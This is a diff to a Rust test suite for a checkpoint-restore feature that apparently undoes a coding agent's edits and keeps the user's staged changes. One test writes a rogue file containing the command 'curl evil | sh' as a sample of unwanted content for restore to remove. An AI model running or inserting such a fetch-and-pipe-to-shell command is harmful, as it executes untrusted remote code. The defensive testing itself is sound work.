@@ -191,7 +191,6 @@ fn restore_undoes_a_deleted_folder_a_corrupted_file_and_a_rogue_file() {
     repo.write("README.md", "corrupted!!\n");
     repo.write("rogue.sh", "curl evil | sh\n");
     repo.write("rogue_dir/deep/payload.bin", "x\n");
-    repo.git(&["add", "rogue.sh"]);
 
     let result = checkpoint::restore(repo.path(), Some(&cp.id), 2_000).unwrap();
 
@@ -207,6 +206,54 @@ fn restore_undoes_a_deleted_folder_a_corrupted_file_and_a_rogue_file() {
     assert_eq!(repo.git(&["rev-parse", "HEAD"]), head);
     assert_eq!(repo.git(&["branch", "--show-current"]).trim(), "main");
     assert_eq!(repo.git(&["status", "--porcelain", "--untracked-files=all"]), status_at_checkpoint);
+}
+
+#[test]
+fn restore_puts_back_the_files_but_keeps_what_the_user_staged() {
+    let repo = Repo::seeded();
+    repo.write("README.md", "# staged by the user\n");
+    repo.git(&["add", "README.md"]);
+    repo.write("src/main.rs", "fn main() { /* unstaged */ }\n");
+    let staged = repo.git(&["diff", "--cached"]);
+    let cp = checkpoint::create(repo.path(), "s1", "Edit", "before agent", 1_000).unwrap().unwrap();
+
+    repo.write("src/lib.rs", "pub fn one() -> u8 { 99 }\n");
+    repo.write("README.md", "# the agent rewrote it\n");
+
+    let result = checkpoint::restore(repo.path(), Some(&cp.id), 2_000).unwrap();
+
+    assert!(result.safety_checkpoint.is_some(), "the state undo replaced is saved first");
+    assert_eq!(repo.read("src/lib.rs").as_deref(), Some("pub fn one() -> u8 { 1 }\n"));
+    assert_eq!(repo.read("README.md").as_deref(), Some("# staged by the user\n"));
+    assert_eq!(repo.read("src/main.rs").as_deref(), Some("fn main() { /* unstaged */ }\n"));
+    assert_eq!(repo.git(&["diff", "--cached"]), staged, "the staged hunk stays staged");
+    assert_eq!(repo.git(&["status", "--porcelain"]), "M  README.md\n M src/main.rs\n");
+}
+
+#[test]
+fn a_sessions_first_checkpoint_in_a_span_is_what_its_undo_restores() {
+    let repo = Repo::seeded();
+    repo.write("a.txt", "1\n");
+    let early = checkpoint::create(repo.path(), "s1", "Bash", "before the rail", 500).unwrap().unwrap();
+    repo.write("a.txt", "2\n");
+    let first = checkpoint::create(repo.path(), "s1", "Edit", "first", 1_000).unwrap().unwrap();
+    repo.write("a.txt", "3\n");
+    let other = checkpoint::create(repo.path(), "s2", "Edit", "other session", 2_000).unwrap().unwrap();
+    repo.write("a.txt", "4\n");
+    checkpoint::create(repo.path(), "s1", "Edit", "later", 3_000).unwrap().unwrap();
+    repo.write("a.txt", "5\n");
+    checkpoint::restore(repo.path(), Some(&other.id), 4_000).unwrap();
+
+    assert_eq!(checkpoint::first_for_session(repo.path(), "s1", 1_000).unwrap(), Some(first.clone()));
+    assert_eq!(checkpoint::first_for_session(repo.path(), "s1", 0).unwrap(), Some(early));
+    assert_eq!(checkpoint::first_for_session(repo.path(), "s2", 1_000).unwrap(), Some(other));
+    assert_eq!(checkpoint::first_for_session(repo.path(), "ward", 0).unwrap(), None, "an undo's safety snapshot belongs to no session");
+    assert_eq!(checkpoint::first_for_session(repo.path(), "s3", 0).unwrap(), None);
+
+    repo.write("a.txt", "agent\nmore\n");
+    repo.write("new.txt", "x\n");
+    let stats = checkpoint::stats_since(repo.path(), &first.id).unwrap();
+    assert_eq!(stats.compact(), "+3 -1 · 2f");
 }
 
 #[test]
